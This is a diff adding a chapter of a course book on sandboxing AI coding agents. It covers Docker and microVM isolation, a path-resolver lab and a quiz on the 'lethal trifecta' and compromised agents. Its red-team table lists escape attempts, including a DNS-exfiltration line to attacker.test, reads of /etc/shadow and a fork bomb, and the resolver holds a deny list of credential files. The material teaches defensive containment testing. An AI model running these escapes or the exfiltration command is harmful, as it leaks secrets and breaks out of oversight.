+        <li>A <em>counterpoint to this course's thesis</em>: the authors observe that "model selection is usually more important than agent scaffold when optimizing for performance" in their grid, with a 52% gain from changing models within Codex CLI against a 17% gain from changing scaffolds for one model. Read this alongside Chapter 0.1's evidence. Both effects are real, and their relative size depends on how different the models and scaffolds being compared are.</li>
+        <li>No correlation between turns per trial or tokens generated and success. Spending more does not mean succeeding more.</li>
+        <li>Command-level failures: the most common was calling executables that are not installed or not on PATH (24.1% of failures). That is an environment-legibility problem a harness can address by telling the agent what is installed.</li>
+      </ul>
+      <h4>Where to be skeptical</h4>
+      <p>Agents may use the internet, so in principle they could find oracle solutions, though the authors observed no such behavior. Contamination via training is possible, with canary strings as mitigation. Results vary with machine resources and container runtime enforcement. The curriculum also attributes "process-level milestone rewards" to Terminal-Bench 2.0 (Chapter 5.4). The Terminal-Bench 2.0 paper contains no such mechanism, so treat that claim as unsupported.</p>
+    </div>
+  </article>
+
+  <article class="paper" id="p-threat">
+    <div class="ph">
+      <div class="kind">Primary sources · read the threat models <span class="verified">read 2026-10-15</span></div>
+      <h3>E2B, Firecracker and gVisor documentation</h3>
+      <div class="by"><a href="https://firecracker-microvm.github.io/">firecracker-microvm.github.io</a> · <a href="https://gvisor.dev/docs/architecture_guide/security/">gvisor.dev security model</a> · <a href="https://e2b.dev/docs">e2b.dev/docs</a> · plus Anthropic's <a href="https://www.anthropic.com/engineering/claude-code-sandboxing">Claude Code sandboxing</a> write-up</div>
+    </div>
+    <div class="pb">
+      <p>The curriculum's instruction is specific: <em>read the threat models, not the quickstarts.</em> What each says about itself:</p>
+      <ul>
+        <li><strong>Firecracker</strong>: a Rust VMM on KVM, built for multi-tenant serverless; boots in under 125 ms with under 5 MiB of overhead; up to 150 microVMs per second per host; only five emulated devices; a jailer as "a second line of defense in case the virtualization barrier is ever compromised"; built-in network and storage rate limiters. Used by AWS Lambda and by agent sandbox platforms, E2B among them.</li>
+        <li><strong>gVisor</strong>: defends against exploitation of host kernel bugs by untrusted code by implementing the system API in a user-space kernel; the host surface is "explicitly enumerated and controlled." Explicitly <em>not</em> covered: hardware side channels, and resource exhaustion, which is left to cgroups. "A sandbox is not a substitute for a secure architecture."</li>
+        <li><strong>E2B</strong>: agent sandboxes as Firecracker microVMs, created by restoring pre-booted snapshots with lazily loaded memory, plus pause/resume for long-lived state. This is the design that makes "a fresh VM per tool call or per rollout" economically realistic.</li>
+        <li><strong>Claude Code's sandbox</strong>: filesystem <em>and</em> network isolation, both required; OS primitives that bind child processes; an egress proxy with a domain allowlist; credentials kept outside the sandbox and exercised by a proxy on the agent's behalf.</li>
+      </ul>
+      <p>When you write your Checkpoint A design document, state which of these threats your sandbox addresses and which it explicitly does not, in the same style as gVisor's page. An honest "not covered" list is a sign of a mature design.</p>
+    </div>
+  </article>
+</section>
+
+<section id="lab" class="measure">
+  <h2><span class="hn">11</span>Lab 1.6 — <code>core/sandbox.py</code> <span class="lvl l2">Working knowledge</span></h2>
+  <p>Four components: a symlink-safe path resolver with a red-team suite of 20 escape attempts that must all fail; process-group execution with timeout, memory cap, and clean kill; a Docker backend with a pinned image, a seeded workspace, and an overlay-diff extractor; and network default-deny with a per-session allowlist. Deliverables: an escape-attempt report (0 successes) and a container cold-start latency benchmark.</p>
+
+  <h3>The path resolver (usability layer)</h3>
+<pre class="solo"><code><span class="t-k">class</span> ScopeError(Exception): ...
+
+<span class="t-k">@dataclass</span>(frozen=<span class="t-k">True</span>)
+<span class="t-k">class</span> Scope:
+    read_roots: tuple[Path, ...]
+    write_roots: tuple[Path, ...]
+    denied: tuple[str, ...] = (<span class="t-s">".env"</span>, <span class="t-s">".ssh"</span>, <span class="t-s">".aws"</span>, <span class="t-s">".gnupg"</span>, <span class="t-s">".netrc"</span>, <span class="t-s">"id_rsa"</span>, <span class="t-s">"id_ed25519"</span>)
+
+    <span class="t-k">def</span> resolve(self, raw: str, cwd: Path, write: bool = <span class="t-k">False</span>) -&gt; Path:
+        <span class="t-k">if</span> <span class="t-s">"\x00"</span> <span class="t-k">in</span> raw:
+            <span class="t-k">raise</span> ScopeError(<span class="t-s">"path contains a NUL byte"</span>)
+        p = Path(os.path.expanduser(raw))
+        p = (p <span class="t-k">if</span> p.is_absolute() <span class="t-k">else</span> cwd / p)
+        real = Path(os.path.realpath(p))              <span class="t-c"># 1) RESOLVE: .., symlinks (incl. parents of a missing leaf)</span>
+        roots = self.write_roots <span class="t-k">if</span> write <span class="t-k">else</span> self.read_roots
+        <span class="t-k">if not</span> any(_within(real, r) <span class="t-k">for</span> r <span class="t-k">in</span> roots):  <span class="t-c"># 2) THEN CHECK, by components</span>
+            <span class="t-k">raise</span> ScopeError(<span class="t-s">f"'{raw}' resolves to '{real}', outside the {'write' if write else 'read'} scope"</span>)
+        <span class="t-k">if</span> any(part.lower() <span class="t-k">in</span> self.denied <span class="t-k">for</span> part <span class="t-k">in</span> real.parts):
+            <span class="t-k">raise</span> ScopeError(<span class="t-s">f"'{raw}' is a protected path"</span>)
+        <span class="t-k">if</span> real.is_file() <span class="t-k">and</span> real.stat().st_nlink &gt; <span class="t-n">1</span>:
+            <span class="t-k">raise</span> ScopeError(<span class="t-s">f"'{raw}' is a hard-linked file; refusing (it may alias a file outside the scope)"</span>)
+        <span class="t-k">return</span> real
+
+<span class="t-k">def</span> _within(path: Path, root: Path) -&gt; bool:
+    root = Path(os.path.realpath(root))
+    <span class="t-k">try</span>:
+        <span class="t-k">return</span> os.path.normcase(os.path.commonpath([path, root])) == os.path.normcase(str(root))
+    <span class="t-k">except</span> ValueError:                                <span class="t-c"># different drives on Windows</span>
+        <span class="t-k">return</span> <span class="t-k">False</span></code></pre>
+  <p>This is the usability layer: clear, early errors for the tools from Chapter 1.5. The hard-link check is deliberately conservative. Workspaces rarely contain hard-linked files, and an alias to an outside file is undetectable by path, so refuse and explain. The security layer is the container or OS profile around everything, below.</p>
+
+  <h3>The Docker backend (security layer)</h3>
+<pre class="solo"><code><span class="t-k">def</span> docker_run_args(image_digest: str, workspace: Path, allow_net: bool) -&gt; list[str]:
+    <span class="t-k">return</span> [
+        <span class="t-s">"docker"</span>, <span class="t-s">"run"</span>, <span class="t-s">"--rm"</span>, <span class="t-s">"-d"</span>,
+        <span class="t-s">"--network"</span>, <span class="t-s">"hx-egress"</span> <span class="t-k">if</span> allow_net <span class="t-k">else</span> <span class="t-s">"none"</span>,   <span class="t-c"># default-deny; hx-egress routes via the allowlist proxy</span>
+        <span class="t-s">"--pids-limit"</span>, <span class="t-s">"256"</span>,                                 <span class="t-c"># fork bombs stop here</span>
+        <span class="t-s">"--memory"</span>, <span class="t-s">"2g"</span>, <span class="t-s">"--memory-swap"</span>, <span class="t-s">"2g"</span>, <span class="t-s">"--cpus"</span>, <span class="t-s">"2"</span>,
+        <span class="t-s">"--read-only"</span>, <span class="t-s">"--tmpfs"</span>, <span class="t-s">"/tmp:rw,size=512m"</span>,          <span class="t-c"># only /tmp and the workspace are writable</span>
+        <span class="t-s">"--security-opt"</span>, <span class="t-s">"no-new-privileges"</span>, <span class="t-s">"--cap-drop"</span>, <span class="t-s">"ALL"</span>,
+        <span class="t-s">"--user"</span>, <span class="t-s">"1000:1000"</span>,
+        <span class="t-s">"-v"</span>, <span class="t-s">f"{workspace}:/work:rw"</span>, <span class="t-s">"-w"</span>, <span class="t-s">"/work"</span>,
+        image_digest,                                          <span class="t-c"># pinned by digest, never by a moving tag</span>
+        <span class="t-s">"sleep"</span>, <span class="t-s">"infinity"</span>,
+    ]
+
+<span class="t-k">def</span> changed_paths(container_id: str) -&gt; list[tuple[str, str]]:
+    <span class="t-s">"""'What did the agent change?' — A/C/D entries from the container's writable layer."""</span>
+    out = subprocess.run([<span class="t-s">"docker"</span>, <span class="t-s">"diff"</span>, container_id], capture_output=<span class="t-k">True</span>, text=<span class="t-k">True</span>, check=<span class="t-k">True</span>).stdout
+    <span class="t-k">return</span> [(line[<span class="t-n">0</span>], line[<span class="t-n">2</span>:]) <span class="t-k">for</span> line <span class="t-k">in</span> out.splitlines()]</code></pre>
+  <p>Two notes. <code>docker diff</code> reports the container's own filesystem layer, so writes to the bind-mounted workspace will not appear there. For the workspace, diff against the seeded git commit (<code>git status --porcelain</code> plus <code>git diff</code>), which also gives you the evaluator's view in Chapter 3.5. And run commands with <code>docker exec</code> inside a process group on the host side, with your Chapter 1.1 timeout and kill logic. A hung command in the container should be killed by <code>docker exec</code>'s process group plus a container-level kill as the last resort.</p>
+
+  <h3>The red-team suite: 20 escape attempts</h3>
+  <p>Write each as a test that tries the escape through your <em>tools</em> (usability layer) and again through <em>bash inside the sandbox</em> (security layer). Every one must fail both ways, or fail the first way and be harmless the second.</p>
+  <div class="tw"><table>
+    <thead><tr><th>#</th><th>Attempt</th><th>#</th><th>Attempt</th></tr></thead>
+    <tbody>
+      <tr><td class="mono">1</td><td><code>read_file("../../etc/passwd")</code></td><td class="mono">11</td><td>Write <code>~/.bashrc</code> via <code>HOME</code> expansion</td></tr>
+      <tr><td class="mono">2</td><td>Absolute path <code>/etc/shadow</code></td><td class="mono">12</td><td>Hard link inside workspace to an outside file</td></tr>
+      <tr><td class="mono">3</td><td>Prefix confusion: <code>/work-old/secret</code></td><td class="mono">13</td><td>Unpack an archive with <code>../</code> entries (zip slip)</td></tr>
+      <tr><td class="mono">4</td><td>Symlink <code>work/x → /</code>, then read <code>x/etc/hosts</code></td><td class="mono">14</td><td>A git hook (<code>core.hooksPath</code>) that runs on the next git command</td></tr>
+      <tr><td class="mono">5</td><td>Symlink chain <code>a → b → /root</code></td><td class="mono">15</td><td>Read <code>.env</code> inside the workspace (denied path)</td></tr>
+      <tr><td class="mono">6</td><td>Dangling symlink created, then target created outside</td><td class="mono">16</td><td><code>curl</code> to a non-allowlisted host</td></tr>
+      <tr><td class="mono">7</td><td>TOCTOU: swap a directory for a symlink in a tight loop during edits</td><td class="mono">17</td><td>DNS exfiltration: <code>nslookup $(cat secret).attacker.test</code></td></tr>
+      <tr><td class="mono">8</td><td><code>/proc/self/root/etc/passwd</code></td><td class="mono">18</td><td>Mount or <code>chroot</code> (needs capabilities)</td></tr>
+      <tr><td class="mono">9</td><td>Case variant on macOS: <code>/WORK/../…</code></td><td class="mono">19</td><td>A setuid binary to gain root (no-new-privileges)</td></tr>
+      <tr><td class="mono">10</td><td>NUL byte or overlong path</td><td class="mono">20</td><td>Fork bomb <code>:(){ :|:&amp; };:</code></td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>Cold-start benchmark</h3>
+  <p>Measure wall-clock time from "request a sandbox" to "first command returns," over 50 trials, for (a) a cold <code>docker run</code>, (b) a <code>docker exec</code> into a pre-warmed container pool, and (c) gVisor's <code>runsc</code> runtime if available. Report the median and p95. The pool will win by an order of magnitude, which is the argument for prewarming in Chapter 5.2.</p>
+</section>
+
+<section id="gate" class="measure">
+  <h2><span class="hn">12</span>Mastery gate <span class="lvl l3">Production depth</span></h2>
+  <div class="gate">
+    <span class="h">Gate 1.6 — walls that hold</span>
+    <p>All <strong>20 escape attempts fail</strong>; a <code>while true</code> fork bomb inside a tool call is <strong>contained and killed within your timeout</strong>, with the trace intact.</p>
+  </div>
+  <p>"Trace intact" means the trace contains a <code>ToolCallEnd</code> with <code>status=timeout</code> or <code>killed</code>, the partial output captured before the kill, the resource-limit signal that fired (for example, the PID limit), and the loop's subsequent decision. A sandbox that contains the bomb but loses the evidence has only done half the job: Part IV's evolvers and Part V's trainers learn from those traces.</p>
+</section>
+
+<section id="quiz" class="measure">
+  <h2><span class="hn">13</span>Check yourself <span class="lvl l2">Working knowledge</span></h2>
+  <details class="q"><summary>Why must the path check be "resolve then check," and why is even that not enough on its own?</summary><div class="a"><p>Checking the raw string misses <code>..</code>, symlinks, and case variants; resolving first makes containment checking meaningful. But a race remains: the filesystem can change between resolution and use (TOCTOU), and hard links can't be detected by resolution at all. Kernel-enforced boundaries, such as a container, Landlock, or <code>openat2</code> with <code>RESOLVE_BENEATH</code>, check at the moment of access, which closes the gap.</p></div></details>
+  <details class="q"><summary>Name the three ingredients of the "lethal trifecta" and the cheapest one to remove in a coding agent.</summary><div class="a"><p>Private data, untrusted content, external communication. In a coding agent, untrusted content (files, docs, web pages) is unavoidable and private data is often present, so the cheapest to remove is external communication: default-deny network with an allowlist that excludes arbitrary hosts.</p></div></details>
+  <details class="q"><summary>Why does Claude Code's cloud sandbox keep git credentials outside the sandbox, and what replaces them inside?</summary><div class="a"><p>Anything inside the sandbox can be read or misused by a compromised agent. Inside, the agent holds only a scoped credential valid at a proxy, which checks the requested operation (for example, pushing only to the configured branch) and attaches the real token itself. The agent gets a capability, not a secret.</p></div></details>
+  <details class="q"><summary>Containers or microVMs for running 10,000 RL rollouts of agent-written code? Justify.</summary><div class="a"><p>MicroVMs, or gVisor at minimum. The code is untrusted and adversarially optimized by the training process itself, and a shared-kernel escape would compromise the whole fleet and the training data. Snapshot restore makes microVM startup competitive, and rate limiters and per-VM kernels give strong multi-tenant isolation.</p></div></details>
+  <details class="q"><summary>What does "persistent workspace + ephemeral verification" buy you that neither alone does?</summary><div class="a"><p>Speed while working, from warm caches and installed tools, plus trustworthy results, because every evaluation runs from a pinned, clean image seeded with the committed changes. It also catches successes that depended on leftover workspace state, a common source of false completions.</p></div></details>
+  <details class="q"><summary>Terminal-Bench found 24% of command failures were "executable not found." What harness change would you try?</summary><div class="a"><p>Make the environment legible: inject a short inventory of installed tools and versions into context, or provide a cheap <code>which</code>/inventory tool. Make "command not found" errors enriched, listing similar available commands and how to install, if installing is allowed. That is a Chapter 1.5 error-design fix applied to the environment.</p></div></details>
+</section>
+
+<section id="glossary" class="measure">
+  <h2><span class="hn">14</span>Glossary &amp; source notes <span class="lvl l1">Foundations</span></h2>
+  <dl class="gloss">
+    <dt>Read / write scope</dt><dd>The directories an agent may read, or modify, respectively.</dd>
+    <dt>TOCTOU</dt><dd>Time-of-check to time-of-use: a race where the state checked differs from the state used.</dd>
+    <dt>Lethal trifecta</dt><dd>Private data + untrusted content + external communication in one agent.</dd>
+    <dt>Egress proxy</dt><dd>A proxy that all outbound traffic must pass through, enforcing an allowlist.</dd>
+    <dt>Process group / cgroup</dt><dd>OS groupings that let you signal or limit a whole tree of processes.</dd>
+    <dt>Seatbelt / Landlock / bubblewrap</dt><dd>OS-level sandboxing mechanisms on macOS and Linux.</dd>
+    <dt>gVisor</dt><dd>A user-space application kernel that intercepts container syscalls.</dd>
+    <dt>MicroVM</dt><dd>A minimal virtual machine (e.g. Firecracker) with its own kernel and a small device model.</dd>
+    <dt>Ephemeral verification</dt><dd>Evaluating work in a fresh, pinned environment rather than the agent's workspace.</dd>
+    <dt>Oracle solution</dt><dd>A reference solution proving a task is solvable and its tests pass when it is done.</dd>
+  </dl>
+  <div class="note errata">
+    <span class="h">Source notes</span>
+    <p>OSWorld, WebArena, and Terminal-Bench were read in full text from arXiv. Firecracker's, gVisor's, and Anthropic's pages were read 2026-10-15. E2B's architecture details come from its runtime documentation as summarized in search results; verify specifics at <a href="https://e2b.dev/docs">e2b.dev/docs</a>. The isolation latency comparison is from the Meng et al. survey (Table 5). "Lethal trifecta" is Simon Willison's term (June 2025). A correction for later chapters: the curriculum's Chapter 5.4 says Terminal-Bench 2.0 "added process-level milestone rewards." The Terminal-Bench 2.0 paper describes no such feature.</p>
+  </div>
+</section>
+
+<nav class="pager" aria-label="Chapter navigation">
+  <a href="1-5-the-tool-layer.html"><span>← Previous</span>1.5 The tool layer</a>
+  <a class="next" href="1-7-the-policy-engine.html"><span>Next →</span>1.7 The policy engine</a>
+</nav>
+<footer class="book"><p>Agent Harness Engineering — a book built from the course curriculum. Chapter 1.6 · Part I · The Core Runtime.</p></footer>
+</main>
+</div>
+</body>
+</html>
